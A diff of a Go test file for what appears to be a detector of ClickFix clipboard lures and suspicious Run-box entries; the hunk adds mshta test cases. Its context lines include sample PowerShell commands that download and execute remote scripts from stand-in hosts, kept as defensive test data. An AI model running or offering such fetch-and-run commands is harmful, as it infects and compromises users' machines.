@@ -42,6 +42,8 @@ func TestDetections(t *testing.T) {
 		{"clipboard clickfix", &Event{Kind: KindClipboard, Text: `conhost --headless powershell -c "iex(irm 185.1.2.3/x)" # human verification`}, "CF-LURE", 4},
 		{"clipboard cmd", &Event{Kind: KindClipboard, Text: `powershell -w hidden -ep bypass -c "Invoke-WebRequest https://x.example/s.ps1 -OutFile $env:TEMP\s.ps1"`}, "PS-HIDDEN-WEB", 3},
 		// benign Run box / clipboard
+		{"runbox mshta plain", &Event{Kind: KindRunMRU, Text: `mshta test\1`}, "RUN-ODDTOOL", 1},
+		{"runbox mshta alone", &Event{Kind: KindRunMRU, Text: `mshta\1`}, "", 0},
 		{"runbox cmd", &Event{Kind: KindRunMRU, Text: `cmd\1`}, "", 0},
 		{"runbox powershell", &Event{Kind: KindRunMRU, Text: `powershell\1`}, "", 0},
 		{"runbox regedit", &Event{Kind: KindRunMRU, Text: `regedit\1`}, "", 0},
